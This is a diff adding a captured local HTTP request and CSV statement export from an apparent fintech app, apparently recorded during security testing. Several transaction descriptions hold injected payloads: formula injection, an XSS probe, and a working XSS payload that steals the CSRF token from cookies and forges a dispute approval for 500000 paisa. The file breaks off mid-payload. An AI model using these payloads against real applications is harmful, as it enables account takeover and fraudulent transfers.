@@ -1,0 +1,63 @@
+GET /statements/export.csv HTTP/1.1
+Host: 127.0.0.1:8000
+Cookie: csrftoken=SJyZvxP7dBH91r2PUwAZac1ZHALcrUdR; sessionid=nqp1p7ubkcxha4ucqsrczz2f8vf3rgbe
+
+----- RESPONSE -----
+HTTP/1.1 200 OK
+Date: Fri, 04 Dec 2026 18:20:59 GMT
+Server: WSGIServer/0.2 CPython/3.12.0
+Content-Type: text/csv
+Content-Disposition: attachment; filename="fintrix-statement.csv"
+X-Frame-Options: DENY
+Content-Length: 6474
+Vary: Cookie
+X-Content-Type-Options: nosniff
+Referrer-Policy: same-origin
+Cross-Origin-Opener-Policy: same-origin
+
+Date,Reference,Direction,Counterparty,Amount (PKR),Status,Description
+2026-12-04 18:20,FTX-FEB6BEFE32,Debit,umamah,1.00,Flagged,=1+1
+2026-12-04 18:20,FTX-9E04B89090,Debit,umamah,1.00,Flagged,Pocket money
+2026-12-04 18:20,FTX-6C9A6A9BB4,Debit,rayyan,1.00,Flagged,Payment for order
+2026-12-04 18:20,FTX-1E34536DBF,Credit,rayyan,100.00,Completed,Monthly savings
+2026-12-04 18:20,FTX-5AC0048C8D,Credit,rayyan,100.00,Completed,Monthly savings
+2026-12-04 18:20,FTX-9E384693A2,Credit,rayyan,100.00,Completed,Monthly savings
+2026-12-04 18:20,FTX-D770472EBD,Credit,rayyan,100.00,Completed,Monthly savings
+2026-12-04 18:20,FTX-1A0DD18EF8,Credit,rayyan,100.00,Completed,Monthly savings
+2026-12-04 18:20,FTX-00ACCE8D0E,Debit,umamah,1.00,Completed,"<img src=x onerror=""window.fintrixProbe=1"">"
+2026-12-04 18:20,FTX-5A788EC672,Debit,umamah,10.00,Completed,Taxi fare
+2026-12-04 18:20,FTX-7797300A7F,Debit,umamah,10.00,Completed,Lunch
+2026-12-04 18:20,FTX-B0E4E88847,Debit,rayyan,2500.00,Flagged,Laptop repair
+2026-12-04 18:20,FTX-CF1E953DF0,Debit,umamah,1.00,Completed,Groceries
+2026-12-04 18:18,FTX-F3B1F0BDE2,Credit,umamah,5.00,Completed,
+2026-12-04 18:07,FTX-A4E9C33626,Credit,rayyan,1.00,Flagged,"<img src=x onerror=""fetch('/api/disputes/16/approve',{method:'POST',headers:{'Content-Type':'application/json','X-CSRFToken':document.cookie.split('csrftoken=')[1].split(';')[0]},body:JSON.stringify({amount_paisa:500000})})"">"
+2026-12-04 18:07,FTX-DDAD026B07,Credit,rayyan,1.00,Flagged,Dinner split
+2026-12-04 18:07,FTX-958164D846,Debit,umamah,3000.00,Completed,Large transfer after the change
+2026-12-04 18:07,FTX-148EC00ED1,Debit,umamah,3000.00,Flagged,Control transfer
+2026-12-04 18:07,FTX-16B4264D28,Debit,umamah,1.00,Flagged,=1+1
+2026-12-04 18:07,FTX-44A9691E33,Debit,umamah,1.00,Flagged,Pocket money
+2026-12-04 18:07,FTX-4E6700177C,Debit,rayyan,1.00,Flagged,Payment for order
+2026-12-04 18:07,FTX-0FEDB0BCCC,Credit,rayyan,100.00,Completed,Monthly savings
+2026-12-04 18:07,FTX-6C7F10E792,Credit,rayyan,100.00,Completed,Monthly savings
+2026-12-04 18:07,FTX-59F4F6C1AC,Credit,rayyan,100.00,Completed,Monthly savings
+2026-12-04 18:07,FTX-48540705F3,Credit,rayyan,100.00,Completed,Monthly savings
+2026-12-04 18:07,FTX-274A43E26F,Credit,rayyan,100.00,Completed,Monthly savings
+2026-12-04 18:07,FTX-1FA0932C7C,Debit,umamah,1.00,Completed,"<img src=x onerror=""window.fintrixProbe=1"">"
+2026-12-04 18:07,FTX-6FE2C616B1,Debit,umamah,10.00,Completed,Taxi fare
+2026-12-04 18:07,FTX-A6AA139B18,Debit,umamah,10.00,Completed,Lunch
+2026-12-04 18:07,FTX-D77726594D,Debit,rayyan,2500.00,Flagged,Laptop repair
+2026-12-04 18:07,FTX-CF22C1502A,Debit,umamah,1.00,Completed,Groceries
+2026-12-04 17:36,FTX-3416790CB5,Credit,rayyan,25.00,Flagged,
+2026-12-04 17:35,FTX-B7C728FEB8,Credit,rayyan,100.00,Flagged,Monthly savings
+2026-12-04 17:35,FTX-4129CDE47D,Credit,rayyan,100.00,Completed,Monthly savings
+2026-12-04 17:35,FTX-48BD7BCD85,Credit,rayyan,100.00,Completed,Monthly savings
+2026-12-04 17:35,FTX-4B9B7B2D54,Credit,rayyan,100.00,Completed,Monthly savings
+2026-12-04 17:35,FTX-9BF08D410F,Credit,rayyan,100.00,Completed,Monthly savings
+2026-12-04 17:35,FTX-814E4C5E72,Credit,rayyan,1.00,Completed,"<img src=x onerror=""fetch('/api/disputes/11/approve',{method:'POST',headers:{'Content-Type':'application/json','X-CSRFToken':document.cookie.split('csrftoken=')[1].split(';')[0]},body:JSON.stringify({amount_paisa:500000})})"">"
+2026-12-04 17:35,FTX-B5D4FC4D92,Credit,rayyan,1.00,Completed,Dinner split
+2026-12-04 17:35,FTX-50A162F2A5,Debit,umamah,3000.00,Completed,Large transfer after the change
+2026-12-04 17:35,FTX-63CBF2EB68,Debit,umamah,3000.00,Flagged,Control transfer
+2026-12-04 17:35,FTX-32C4266256,Debit,umamah,1.00,Flagged,=1+1
+2026-12-04 17:35,FTX-58436B6072,Debit,umamah,1.00,Flagged,Pocket money
+2026-12-04 17:35,FTX-CFC13C87EA,Debit,rayyan,1.00,Flagged,Payment for order
+2026-12-04 17:35,FTX-7AF5054AD3,Debit,umamah,1.00,Completed,"<img src=x onerror=""window.fintri
